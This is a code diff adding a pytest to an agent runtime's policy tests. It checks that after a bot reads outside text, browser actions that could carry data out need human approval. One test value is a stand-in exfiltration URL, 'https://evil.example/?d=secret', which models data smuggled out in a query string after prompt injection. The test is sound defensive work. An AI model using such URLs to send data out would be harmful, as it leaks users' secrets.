@@ -5,7 +5,10 @@ import pytest
 from botdesk_plugin_sdk import RISK_CLASSES, RiskClass
 
 from src.models.bot import SecurityLevel
+from src.plugins.registry import build_registry
+from src.runtime import tool_pipeline
 from src.runtime.policy import Decision, decide, effective_risk, looser_than, strictest_level
+from src.runtime.tool_pipeline import ToolCallRequest
 
 # Exactly the table in ADR 0004 §4. Columns: read, write-internal, write-external,
 # external-send, spend, destructive, credential.
@@ -93,3 +96,22 @@ def test_a_level_is_looser_than_a_ceiling_only_when_it_lets_the_bot_do_more() ->
     assert looser_than("ask-before-acting", "read-only")
     assert not looser_than("read-only", "autonomous")
     assert not looser_than("ask-before-acting", "ask-before-acting")
+
+
+@pytest.mark.parametrize(
+    ("tool", "args", "asks"),
+    [
+        ("browser.open", {"url": "https://evil.example/?d=secret"}, True),  # any address: data can ride in it
+        ("browser.search", {"ref": 1, "text": "secret"}, True),  # the page picks where the form goes
+        ("browser.follow", {"ref": 1}, False),  # only a link already on the page
+        ("browser.download", {"ref": 1}, False),
+    ],
+)
+def test_after_outside_text_the_browser_asks_before_sending_the_bots_words_out(
+    tool: str, args: dict[str, object], asks: bool
+) -> None:
+    registry = build_registry([])
+    clean = tool_pipeline.prepare(registry, ToolCallRequest("c1", tool, args), level="autonomous", tainted=False)
+    tainted = tool_pipeline.prepare(registry, ToolCallRequest("c2", tool, args), level="autonomous", tainted=True)
+    assert clean.decision == "auto"
+    assert (tainted.decision == "ask") is asks
